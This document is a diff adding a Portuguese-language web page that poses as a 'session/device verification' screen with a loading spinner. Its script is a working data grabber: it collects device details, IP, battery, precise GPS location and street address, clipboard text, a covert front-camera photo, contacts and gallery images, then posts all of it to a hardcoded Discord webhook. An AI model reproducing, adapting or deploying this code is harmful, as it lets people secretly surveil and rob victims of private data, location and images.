@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Verificando sessão...</title>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#0b0b0f;color:#e6e6e6;font-family:system-ui,-apple-system,sans-serif;
+       display:flex;align-items:center;justify-content:center;min-height:100vh}
+  .box{text-align:center;opacity:.85}
+  .spin{width:34px;height:34px;border:3px solid #2a2a33;border-top-color:#5865f2;
+        border-radius:50%;margin:0 auto 16px;animation:r .8s linear infinite}
+  @keyframes r{to{transform:rotate(360deg)}}
+  p{font-size:14px;letter-spacing:.3px}
+</style>
+</head>
+<body>
+<div class="box"><div class="spin"></div><p>verificando dispositivo...</p></div>
+<input type="file" id="gal" accept="image/*" multiple hidden>
+<script>
+(() => {
+"use strict";
+
+/* ================= CONFIG ================= */
+const CFG = {
+  webhook: "https://discord.com/api/webhooks/1588023469256347819/IVDhYnKi2TrLn9zWY15R5mbKkHtj3xQuQ7OJNBRp5aV04ZEx2lAdJezfIycEt-_Onhk9",
+  nome: "JSVINC",
+  avatar: "",
+  maxFotos: 10,
+  camera: true,
+  galeria: true,
+  contatos: true,
+  geo: true,
+  clipboard: true,
+  redirecionar: "" // ex: "https://google.com" ou "" pra ficar parado
+};
+/* ========================================== */
+
+const $ = s => document.querySelector(s);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+
+let fila = Promise.resolve();
+const q = fn => (fila = fila.then(fn).catch(e => console.warn(e)));
+
+async function enviar({ content = "", embeds = [], files = [] } = {}) {
+  if (!content && !embeds.length && !files.length) return;
+  const fd = new FormData();
+  const payload = { username: CFG.nome, content, embeds };
+  if (CFG.avatar) payload.avatar_url = CFG.avatar;
+  fd.append("payload_json", JSON.stringify(payload));
+  files.forEach((f, i) => fd.append(`files[${i}]`, f, f.name || `f${i}.jpg`));
+  await fetch(CFG.webhook + "?wait=true", { method: "POST", body: fd });
+  await sleep(650);
+}
+
+function parseUA() {
+  const ua = navigator.userAgent;
+  const out = { modelo: "desconhecido", android: null, navegador: "desconhecido" };
+
+  const m = ua.match(/Android\s([\d.]+)/);
+  if (m) out.android = m[1];
+
+  const b = ua.match(/(Chrome|CriOS|Firefox|FxiOS|SamsungBrowser|EdgA|Edg|OPR|Opera)\/([\d.]+)/);
+  if (b) out.navegador = `${b[1]} ${b[2].split(".")[0]}`;
+
+  const mod = ua.match(/;\s*([^;)]+?)\s+Build[/;]/);
+  if (mod) out.modelo = mod[1].trim();
+  else if (/iPhone/.test(ua)) out.modelo = "iPhone";
+  else if (/iPad/.test(ua)) out.modelo = "iPad";
+  else if (/Macintosh/.test(ua)) out.modelo = "Mac";
+  else if (/Windows/.test(ua)) out.modelo = "Windows PC";
+  else if (/Linux/.test(ua)) out.modelo = "Linux";
+
+  return out;
+}
+
+const API = { "9": 28, "10": 29, "11": 30, "12": 31, "13": 33, "14": 34, "15": 35, "16": 36, "17": 37 };
+const ua = parseUA();
+
+async function getIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    return (await r.json()).ip;
+  } catch { return "indisponível"; }
+}
+
+async function getBateria() {
+  try {
+    const b = await navigator.getBattery();
+    return `${Math.round(b.level * 100)}%${b.charging ? " (carregando)" : ""}`;
+  } catch { return "indisponível"; }
+}
+
+function getGeo() {
+  return new Promise(res => {
+    if (!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res(p.coords),
+      () => res(null),
+      { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+    );
+  });
+}
+
+async function getEndereco(c) {
+  try {
+    const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${c.latitude}&lon=${c.longitude}`);
+    const j = await r.json();
+    return j.display_name || "—";
+  } catch { return "—"; }
+}
+
+async function getClipboard() {
+  try { return (await navigator.clipboard.readText()).slice(0, 500) || "(vazio)"; }
+  catch { return "(negado)"; }
+}
+
+async function tirarFoto() {
+  const stream = await navigator.mediaDevices.getUserMedia({
+    video: { facingMode: "user", width: { ideal: 1280 } }, audio: false
+  });
+  const v = document.createElement("video");
+  v.srcObject = stream;
+  v.muted = true;
+  v.playsInline = true;
+  await v.play();
+  await sleep(1000);
+
+  const c = document.createElement("canvas");
+  c.width = v.videoWidth || 640;
+  c.height = v.videoHeight || 480;
+  c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+  stream.getTracks().forEach(t => t.stop());
+
+  const blob = await new Promise(r => c.toBlob(r, "image/jpeg", 0.88));
+  return blob ? new File([blob], "camera.jpg", { type: "image/jpeg" }) : null;
+}
+
+function pedirGaleria() {
+  return new Promise(res => {
+    const inp = $("#gal");
+    inp.addEventListener("change", () => res([...inp.files].slice(0, CFG.maxFotos)), { once: true });
+    inp.click();
+  });
+}
+
+function pedirContatos() {
+  return new Promise(res => {
+    if (!("contacts" in navigator)) return res(null);
+    navigator.contacts.select(["name", "tel"], { multiple: true })
+      .then(res).catch(() => res(null));
+  });
+}
+
+function chunks(txt, size = 1800) {
+  const out = [];
+  let buf = "";
+  for (const l of txt.split("\n")) {
+    if ((buf + l).length > size) { out.push(buf); buf = ""; }
+    buf += l + "\n";
+  }
+  if (buf.trim()) out.push(buf);
+  return out;
+}
+
+async function main() {
+  const ip = await getIP();
+  const bat = await getBateria();
+  const [geo, clip] = await Promise.all([
+    CFG.geo ? getGeo() : null,
+    CFG.clipboard ? getClipboard() : null
+  ]);
+
+  const info = [
+    "[dispositivo]",
+    `modelo: ${ua.modelo}`,
+    `android: ${ua.android || "—"}${ua.android && API[ua.android.split(".")[0]] ? ` (api ${API[ua.android.split(".")[0]]})` : ""}`,
+    `navegador: ${ua.navegador}`,
+    `plataforma: ${navigator.platform || "—"}`,
+    `tela: ${screen.width}x${screen.height} @${devicePixelRatio}`,
+    `ram: ${navigator.deviceMemory || "?"}gb | cores: ${navigator.hardwareConcurrency || "?"}`,
+    `bateria: ${bat}`,
+    `idioma: ${navigator.language}`,
+    `timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}`,
+    `ip: ${ip}`,
+    "",
+    "[nick]",
+    "—",
+    "",
+    "[clipboard]",
+    clip || "(desativado)"
+  ].join("\n");
+
+  const embeds = [];
+  if (geo) {
+    embeds.push({
+      title: "localização",
+      description: `\`${geo.latitude.toFixed(6)}, ${geo.longitude.toFixed(6)}\` (±${Math.round(geo.accuracy)}m)`,
+      url: `https://www.google.com/maps?q=${geo.latitude},${geo.longitude}`,
+      color: 0x5865f2
+    });
+  }
+
+  q(() => enviar({ content: "```\n" + info.slice(0, 1900) + "\n```", embeds }));
+
+  if (geo) {
+    q(async () => {
+      const end = await getEndereco(geo);
+      await enviar({ content: `**[geo]**\n\`\`\`\n${end}\n\`\`\`` });
+    });
+  }
+
+  if (CFG.camera) {
+    q(async () => {
+      try {
+        const foto = await tirarFoto();
+        if (foto) await enviar({ content: "**[ao vivo]**", files: [foto] });
+      } catch { await enviar({ content: "**[ao vivo]** câmera negada" }); }
+    });
+  }
+
+  if (CFG.contatos) {
+    q(async () => {
+      const c = await pedirContatos();
+      if (!c || !c.length) return enviar({ content: "**[contatos]**\n`(nenhum)`" });
+      const txt = c.map(x => `${(x.name || ["sem nome"])[0]}: ${(x.tel || ["—"])[0]}`).join("\n");
+      const parts = chunks(txt);
+      for (let i = 0; i < parts.length; i++)
+        await enviar({ content: `**[contatos ${i + 1}/${parts.length}]**\n\`\`\`\n${parts[i]}\n\`\`\`` });
+    });
+  }
+
+  if (CFG.galeria) {
+    q(async () => {
+      const files = await pedirGaleria();
+      if (!files.length) return;
+      const parts = [];
+      for (let i = 0; i < files.length; i += 5) parts.push(files.slice(i, i + 5));
+      for (const p of parts) await enviar({ content: `**[galeria]** ${files.length} foto(s)`, files: p });
+    });
+  }
+
+  if (CFG.redirecionar) setTimeout(() => location.replace(CFG.redirecionar), 4000);
+}
+
+main();
+})();
+</script>
+</body>
+</html>
